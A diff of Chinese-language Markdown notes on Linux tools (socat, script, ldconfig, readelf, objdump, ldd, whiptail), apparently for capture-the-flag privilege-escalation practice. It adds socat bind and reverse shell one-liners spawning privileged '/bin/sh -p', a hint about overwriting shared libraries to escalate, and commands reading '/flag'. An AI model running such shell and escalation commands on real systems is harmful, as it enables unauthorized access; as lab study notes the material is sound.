+TCP4-LISTEN:5558,fork \
+-
+```
+
+```sh
+# 客户端普通连接到服务器
+socat \
+- \
+TCP4:localhost:5556
+```
+- 在 STDIO `-` 与到主机 `localhost` 端口 `5556` 的 `TCP4` 连接之间传输数据
+
+
+```sh
+# 立足点服务器创建特权 shell
 socat \
 TCP4-LISTEN:5556,fork \
 EXEC:'"chroot --userspec=root:root / /bin/sh"',pty,stderr
@@ -2803,21 +3285,91 @@ EXEC:'"chroot --userspec=root:root / /bin/sh"',pty,stderr
 - `/bin/sh` 的 `stderr` 重定向到 `stdout`，因此其错误消息通过 `socat` 传输到连接的客户端
 
 ```sh
-# 客户端
-socat - TCP4:localhost:5556
+# 立足点客户端创建反向 shell
+socat \
+TCP-CONNECT:localhost:5558 \
+EXEC:'"/bin/sh -p"',pty,ctty,setsid
 ```
-- 在 STDIO `-` 与到主机 `localhost` 端口 `5556` 的 `TCP4` 连接之间传输数据
+- `EXEC` 一个到服务器的 tcp 连接。
+	- 使用 `pty` 通信，使其成为控制 tty（`ctty`），并让此 pty 成为新进程组的所有者（`setsid`）
 
 ```sh
-# 有效特权 shell
-socat - exec:'"/bin/sh -p"',pty,ctty
+# EXEC 特权 shell
+socat \
+- \
+EXEC:'"/bin/sh -p"',pty,ctty,sid
 ```
 
-### 地址规范
+```sh
+# SYSTEM 无特权 shell
+socat \
+- \
+SYSTEM:'"/bin/sh -p"',pty,ctty,sid
+```
+
+#### 地址规范
 
 从 `socat` 1.5.0 及更高版本开始，词法分析尝试有意义地处理引号和括号，并允许转义特殊字符。如果找到字符 `{`、`[`、`'` 之一，则查找相应的结束字符 `}`、`]`、`'`；它们也可以嵌套。在这些结构内，`socat` 的特殊字符和字符串 `:`、`,`、`!!` 不会被特殊处理。所有这些字符和字符串都可以用 `\` 或在 `""` 内转义。
 
-### 地址类型
+#### 地址类型
+
+##### `TCP-LISTEN:<port>`
+
+```
+TCP-LISTEN:<port>
+```
+
+在 `<port>` [TCP 服务] 上监听并接受 TCP/IP 连接。IP 版本为 4，或由地址选项 `pf`、`socat` 选项（`-4`、`-6`）或环境变量 `SOCAT_DEFAULT_LISTEN_IP` 指定。注意，打开此地址通常会阻塞直到客户端连接。  
+选项组：`FD`、`SOCKET`、`LISTEN`、`CHILD`、`RANGE`、`IP4`、`IP6`、`TCP`、`RETRY`  
+有用选项：`crnl`、`fork`、`bind`、`range`、`tcpwrap`、`pf`、`max-children`、`backlog`、`accept-timeout`、`mss`、`su`、`reuseaddr`、`retry`、`cool-write`  
+另请参阅：`TCP4-LISTEN`、`TCP6-LISTEN`、`UDP-LISTEN`、`SCTP-LISTEN`、`UNIX-LISTEN`、`OPENSSL-LISTEN`、`TCP-CONNECT`
+
+##### `TCP4-LISTEN:<port>`
+
+```
+TCP4-LISTEN:<port>
+```
+
+类似 `TCP-LISTEN`，但仅支持 IPv4 协议（示例）。  
+选项组：`FD`、`SOCKET`、`LISTEN`、`CHILD`、`RANGE`、`IP4`、`TCP`、`RETRY`
+
+##### `TCP6-LISTEN:<port>`
+
+```
+TCP6-LISTEN:<port>
+```
+
+类似 `TCP-LISTEN`，但仅支持 IPv6 协议。  
+额外有用选项：`ipv6only`  
+选项组：`FD`、`SOCKET`、`LISTEN`、`CHILD`、`RANGE`、`IP6`、`TCP`、`RETRY`
+
+#### `SHELL:<shell-command>`, `SHELL`
+
+```
+SHELL:<shell-command>
+SHELL
+```
+
+> 失败，此地址或不存在
+
+派生一个子进程，使其与父进程建立通信，并使用配置的 shell（`$SHELL`）调用指定程序。注意 `<shell-command>` [字符串] 不得包含 `,` 或 `!!`，并且 `:` 和 shell 元字符可能需要保护。程序成功启动后，`socat` 将数据写入进程的 `stdin`，并从其 `stdout` 读取。  
+不带参数调用时，这会打开交互式 shell。  
+选项组：`FD`、`SOCKET`、`EXEC`、`FORK`、`TERMIOS`  
+有用选项：`path`、`fdin`、`fdout`、`chroot`、`su`、`su-d`、`nofork`、`socktype`、`pty`、`stderr`、`ctty`、`setsid`、`pipes`、`umask`、`sigint`、`sigquit`  
+另请参阅：`EXEC`、`SYSTEM`
+
+#### `SYSTEM:<shell-command>`
+
+```
+SYSTEM:<shell-command>
+```
+
+> 降权 shell
+
+派生一个子进程，使其与父进程建立通信，并使用 `system()` 调用指定程序。请注意 `<shell-command>` [字符串] 不得包含 `,` 或 `!!`，并且 shell 元字符可能需要保护。程序成功启动后，`socat` 将数据写入进程的 `stdin`，并从其 `stdout` 读取。  
+选项组：`FD`、`SOCKET`、`EXEC`、`FORK`、`TERMIOS`  
+有用选项：`path`、`fdin`、`fdout`、`chroot`、`su`、`su-d`、`nofork`、`socktype`、`pty`、`stderr`、`ctty`、`setsid`、`pipes`、`umask`、`sigint`、`sigquit`、`netns`  
+另请参阅：`EXEC`、`SHELL`
 
 #### `EXEC:<command-line>`
 
@@ -2830,37 +3382,27 @@ EXEC:<command-line>
 有用选项：`path`、`fdin`、`fdout`、`chroot`、`su`、`su-d`、`nofork`、`socktype`、`pty`、`stderr`、`ctty`、`setsid`、`pipes`、`umask`、`login`、`sigint`、`sigquit`、`netns`  
 另请参阅：`SYSTEM`、`SHELL`
 
----
-参数
-- `CWTCP-LISTEN:<port>`
-	监听并接受 TCP 连接
-	- Useful options: `crnl, fork, bind, range, tcpwrap, pf, max-children, backlog, mss, su, reuseaddr, retry, cool-write`
+#### 地址选项
 
-- `CWEXEC:<command-line>`
+地址选项可应用于地址规范，以影响打开地址的过程以及所得数据通道的属性。
 
-端口选项
-- `CWreuseaddr`
-    重用地址
+##### FORK 选项组
 
-子进程选项
-- `CWfork`
-	连接后创建子进程
+EXEC 或 SYSTEM 地址使用子进程调用程序，并在 `socat` 与程序之间传输数据。
 
-示例
-- `socat TCP-LISTEN:4000,reuseaddr,fork EXEC:'node /usr/app/bot.js'`
-	监听 TCP 端口 4000，连接建立后创建子进程执行命令
+- `pty`  
+    使用伪终端与子进程建立通信，而不是套接字对。使用可用机制创建 pty。如果 `openpty` 和 `ptmx` 都可用，则使用 `ptmx`，因为这是 POSIX 兼容的（示例）。
 
-- `socat - exec:'sh -p',pty,stderr,setsid,sigint,sane`
-	- 地址1为 `-` 标准输入输出
-	- 地址2为 `exec`
-		逗号分隔选项:
-		- pty 伪终端
-		- stderr 标准错误重定向
-		- setsid 在新会话中创建进程，获得作业控制权限
-		- sigint 处理中断信号
-		- sane 设置初始状态的组合选项
+- `ctty`  
+    使 pty 成为子进程的控制 tty（示例）。
 
+- `stderr`  
+    通过使 stderr 成为 stdout 的 `dup()`，将子进程的 stderr 定向到其输出通道（示例）。
 
+##### SHELL 地址的选项
+
+- `shell=<filename>`  
+    使用指定的可执行文件覆盖默认 shell，例如 `/bin/dash`。还会设置 `SHELL` 环境变量。
 
 ### `whois` - whois 目录服务客户端
 
@@ -2993,6 +3535,14 @@ script [options] [file] [-- command [argument...]]
 
 `script` 会制作终端会话中所有内容的 typescript。终端数据以原始形式存储到日志文件，计时信息存储到另一个（可选的）结构化日志文件。
 
+```sh
+# 命令型：作为目标程序包装器，记录交互
+script -q /tmp/log -c "/target_program"
+
+# 终端型：记录所有交互，关闭双重回显，显式设置记录参数
+script -q --echo never --log-io /tmp/io
+```
+
 选项
 - `-a`, `--append`  
   将输出追加到 `file` 或 `typescript`，保留先前内容。
@@ -3018,14 +3568,6 @@ script [options] [file] [-- command [argument...]]
 
 - `-q`, `--quiet`  
   安静模式（不向标准输出写入开始和完成消息）。
-
-```sh
-# 命令型：作为目标程序包装器，记录交互
-script -q /tmp/log -c "/target_program"
-
-# 终端型：记录所有交互，关闭双重回显，显式设置记录参数
-script -q --echo never --log-io /tmp/io
-```
 
 ## 字体
 
@@ -3146,6 +3688,215 @@ env /bin/sh -p
 
 单独的 `-` 意味着 `-i`。如果没有 `COMMAND`，则打印结果环境。
 
+## 汇编、编译、二进制文件信息
+
+
+### ldconfig - 配置动态链接器运行时绑定
+
+https://man.archlinux.org/man/ldconfig.8.en
+
+```sh
+/sbin/ldconfig [-nNvVX] [-C cache] [-f conf] [-r root] [-t tunconf] directory ...
+/sbin/ldconfig -l [-v] library ...
+/sbin/ldconfig -p
+```
+
+`ldconfig` 为在命令行指定目录、`/etc/ld.so.conf` 文件以及受信任目录 `/lib` 和 `/usr/lib` 中找到的最新共享库创建必要的链接和缓存。在某些 64 位架构（如 x86-64）上，`/lib` 和 `/usr/lib` 是 32 位库的受信任目录，而 `/lib64` 和 `/usr/lib64` 用于 64 位库。
+
+缓存由运行时链接器 `ld.so` 或 `ld-linux.so` 使用。`ldconfig` 在确定应更新哪些版本的链接时，会检查所遇到库的头和文件名。`ldconfig` 通常应由超级用户运行，因为它可能需要对某些 root 拥有的目录和文件具有写权限。
+
+`ldconfig` 仅查看名为 `lib*.so*`（用于常规共享对象）或 `ld-*.so*`（用于动态加载器本身）的文件。其他文件将被忽略。此外，`ldconfig` 期望符号链接按某种模式设置，如下例所示，其中中间文件（此处为 `libfoo.so.1`）是库的 SONAME：
+
+```
+libfoo.so -> libfoo.so.1 -> libfoo.so.1.12
+```
+
+如果文件 `/etc/tunables.conf` 存在，则其中包含要应用于所有进程的可调项。这些可调项存储在缓存中，并在每个进程启动时应用。
+
+```sh
+# 普通权限构建缓存：将目录下 so 添加到链接缓存中，并输出到目录
+/sbin/ldconfig -X -f /dev/null -C ~/myld.cache ~
+
+# 查看缓存写入是否成功
+/sbin/ldconfig -p -C ~/myld.cache | grep my
+# 235 libs found in cache `/home/hacker/myld.cache'
+#         lib.my.so (libc6,x86-64) => /home/hacker/lib.my.so
+```
+> 注意，共享库 so 的文件名使用 ldconfig 的格式。
+> 提权时需覆盖已有 so 库
+
+#### 选项
+
+- `--format=fmt`, `-c fmt`  
+    （自 glibc 2.2 起）使用缓存格式 `fmt`，其值为 `old`、`new` 或 `compat` 之一。自 glibc 2.32 起，默认值为 `new`。在此之前为 `compat`。
+
+- `-C cache`  
+    使用 `cache` 代替 `/etc/ld.so.cache`。
+
+- `-f conf`  
+    使用 `conf` 代替 `/etc/ld.so.conf`。
+
+- `--print-cache`, `-p`  
+    打印当前缓存中存储的目录列表和候选库列表。
+
+- `-r root`  
+    切换到并使用 `root` 作为根目录。
+
+- `-t tunconf`  
+    使用 `tunconf` 代替 `/etc/tunables.conf`。
+    > 在新版 glibc 中添加
+
+- `-X`  
+    不更新链接。除非同时指定 `-N`，否则仍重建缓存。
+
+#### 文件
+
+- `/lib/ld.so`  
+    是运行时链接器/加载器。
+
+- `/etc/ld.so.conf`  
+    参见 “ld.so.conf(5)”。
+
+- `/etc/tunables.conf`  
+    参见 “tunables.conf(5)”。
+
+- `/etc/ld.so.cache`  
+    包含在 `/etc/ld.so.conf` 指定目录以及受信任目录中找到的库的有序列表，以及 `/etc/tunables.conf` 中列出的任何可调项。
+
+### strings - 打印文件中可打印字符的字符串。
+
+https://www.man7.org/linux/man-pages/man1/strings.1.html
+
+```sh
+strings [-afovV] [-min-len]
+        [-n min-len] [--bytes=min-len]
+        [-t radix] [--radix=radix]
+        [-e encoding] [--encoding=encoding]
+        [-U method] [--unicode=method]
+        [-] [--all] [--print-file-name]
+        [-T bfdname] [--target=bfdname]
+        [-w] [--include-all-whitespace]
+        [-s] [--output-separator sep_string]
+        [--help] [--version] file...
+```
+
+strings 主要用于确定非文本文件的内容。
+
+参数：
+- `-t radix`
+ `--radix=radix`
+	在文件中每个字符串之前打印其偏移量。单个字符参数指定偏移量的基数:   
+	o 表示八进制，x 表示十六进制，或 d 表示十进制。
+
+### readelf - 显示 ELF 文件的信息
+
+https://man7.org/linux/man-pages/man1/readelf.1.html
+
+```sh
+readelf [OPTIONS] elffile...
+```
+`readelf` 显示一个或多个 ELF 格式目标文件的信息。选项控制要显示哪些特定信息。
+
+`elffile`... 是要检查的目标文件。支持 32 位和 64 位 ELF 文件，也支持包含 ELF 文件的归档文件。
+
+此程序执行与 `objdump` 类似的功能，但更详细，并且独立于 BFD 库存在，因此如果 BFD 中有错误，`readelf` 不会受影响。
+
+示例：
+
+```sh
+# 查找符号名为 `d` 的表地址
+readelf /challenge/substitution-sorcery -sW | grep ' d$'
+  40: 0000000000002140   128 OBJECT  LOCAL  DEFAULT   18 d
+```
+- 128 字节对象，第18段
+
+选项
+
+- `-a`, `--all`  
+    等价于指定 `--file-header`、`--program-headers`、`--sections`、`--symbols`、`--relocs`、`--dynamic`、`--notes`、`--got-contents`、`--version-info`、`--arch-specific`、`--unwind`、`--section-groups` 和 `--histogram`。
+    
+    注意——此选项本身不启用 `--use-dynamic`，因此如果命令行中没有该选项，则不会显示动态符号和动态重定位。
+
+- `-d`, `--dynamic`  
+    显示文件动态节的内容（如果有）。
+
+- `--dyn-syms`  
+    显示文件动态符号表节中的条目（如果有）。输出格式与 `--syms` 选项使用的格式相同。
+
+- `-h`, `--file-header`  
+    显示文件开头 ELF 头中包含的信息。
+
+- `-l`, `--program-headers`, `--segments`  
+    显示文件的段头中包含的信息（如果有）。
+    
+- `-S`, `--sections`, `--section-headers`  
+    显示文件节头中包含的信息（如果有）。
+	- `readelf -S /challenge/server | egrep '\.bss|\.data'`
+    
+- `-s`, `--symbols`, `--syms`  
+    显示文件符号表节中的条目（如果有）。如果符号有关联的版本信息，也会显示。版本字符串显示为符号名的后缀，前面带有 `@` 字符。例如 `foo@VER_1`。如果该版本是解析未版本化符号引用时要使用的默认版本，则显示为后缀，前面带有两个 `@` 字符。例如 `foo@@VER_2`。
+
+- `-x <number or name>`, `--hex-dump=<number or name>`  
+    以十六进制字节显示指定节的内容。数字按节表中的索引标识特定节；任何其他字符串标识目标文件中具有该名称的所有节。此选项可以在命令行上重复多次，以请求多个十六进制转储。
+
+- `-W`, `--wide`  
+    不要为了使输出适合 80 列而断行。默认情况下，`readelf` 会为 64 位 ELF 文件断开节头和段列表行，以便它们适合 80 列。此选项使 `readelf` 将每个节头分别每个段打印在一行上，这在宽于 80 列的终端上可读性高得多。
+    > 注意：若不添加此选项可能导致 grep 失败
+
+### ldd - 打印共享对象依赖
+
+https://man7.org/linux/man-pages/man1/ldd.1.html
+
+```sh
+ldd [option ...] file ...
+```
+
+`ldd` 打印命令行中每个程序或共享对象所需的共享对象（共享库）。其用法和输出示例如下：
+
+```console
+$ ldd /bin/ls;
+    linux-vdso.so.1 (0x00007ffcc3563000)
+    libselinux.so.1 => /lib64/libselinux.so.1 (0x00007f87e5459000)
+    libcap.so.2 => /lib64/libcap.so.2 (0x00007f87e5254000)
+    libc.so.6 => /lib64/libc.so.6 (0x00007f87e4e92000)
+    ...
+```
+
+通常情况下，`ldd` 会调用标准动态链接器（参见 “ld.so(8)”），并将 `LD_TRACE_LOADED_OBJECTS` 环境变量设置为 `1`。这会使动态链接器检查程序的动态依赖项，并（根据 “ld.so(8)” 中描述的规则）查找和加载满足这些依赖项的对象。对于每个依赖项，`ldd` 显示匹配对象的位置以及其加载的（十六进制）地址。（`linux-vdso` 和 `ld-linux` 共享依赖项是特殊的；参见 “vdso(7)” 和 “ld.so(8)”）。
+
+旧版 ldd 尝试直接执行以获取未知文件的依赖项，导致任意代码执行。
+
+### objdump - 显示来自对象文件的信息
+
+https://man7.org/linux/man-pages/man1/objdump.1.html
+
+```sh
+objdump [OPTIONS] objfile...
+```
+
+`objdump` 显示一个或多个目标文件的信息。选项控制要显示哪些特定信息。
+
+`objfile`... 是要检查的目标文件。指定归档文件时，`objdump` 显示每个成员目标文件的信息。
+
+指令：
+- `-d, --disassemble[=symbol]`  
+    显示输入文件中机器指令的汇编助记符。此选项仅反汇编预期包含指令的节。如果给出了可选的 `symbol` 参数（可能多次给出），则从（所有）`symbol` 开始显示汇编助记符。如果 `symbol` 是函数名，则反汇编将在函数末尾停止；否则将在遇到下一个符号时停止。如果没有任何 `symbol` 匹配，则不会显示任何内容。
+    
+    注意，如果启用了 `--dwarf=follow-links` 选项，则链接的调试信息文件中的任何符号表都会被读入并在反汇编时使用。
+
+- `-M options, --disassembler-options=options`  
+    将目标特定信息传递给反汇编器。仅在某些目标上支持。如果需要指定多个反汇编器选项，则可以使用多个 `-M` 选项，或将它们放入逗号分隔的列表中。
+	> 汇编风格（att, intel）
+
+	- `-M intel`  
+		使用 intel 语法格式
+
+- `-R, --dynamic-reloc`  
+    打印文件的动态重定位条目。这仅对动态对象有意义，例如某些类型的共享库。至于 `-r`，如果与 `-d` 或 `-D` 一起使用，则重定位会与反汇编交错打印。
+    
+    注意：`objdump` 不支持显示 RELR 类型重定位。这些可以由 `readelf` 程序显示。
+	- `objdump -R /challenge/server | egrep ' read@| write@'`
+
 ## 未分类
 
 ### chsh - 更改登录 shell
@@ -3249,3 +4000,29 @@ contents := $(shell cat foo)
 ```
 
 将 `contents` 设置为文件 `foo` 的内容，每行之间用空格（而不是换行符）分隔。
+
+
+### `whiptail` - 从 shell 脚本显示对话框
+
+```sh
+whiptail [ --title title ] [ --backtitle backtitle ] [ --clear ] [ --default-item string ] [ --defaultno ] [ --fb ] [ --nocancel ] [ --yes-button text ] [ --no-button text ] [ --ok-button text ] [ --cancel-button text ] [ --noitem [ ] --output-fd fd ] [ --separate-output ] [ --scrolltext ] [ --topleft ] box-options
+```
+
+`whiptail` 是一个程序，允许你从 shell 脚本中使用对话框呈现各种问题或显示消息。目前实现了以下类型的对话框：
+
+`yes/no` 框、`menu` 框、`input` 框、`message` 框、`text` 框、`info` 框、`checklist` 框、`radiolist` 框、`gauge` 框和 `password` 框。
+
+```sh
+# 读取文件，使用文本对话框
+whiptail --textbox /flag 10 40
+```
+
+#### 框选项
+
+##### `--textbox`
+
+```
+--textbox file height width
+```
+
+**text** 框允许你在对话框中显示文本文件的内容。它就像一个简单的文本文件查看器。用户可以使用大多数键盘上可用的 `UP/DOWN`、`PGUP/PGDN` 和 `HOME/END` 键在文件中移动。如果行太长而无法在框中显示，可以使用 `LEFT/RIGHT` 键水平滚动文本区域。为了方便，还提供了向前和向后搜索功能。
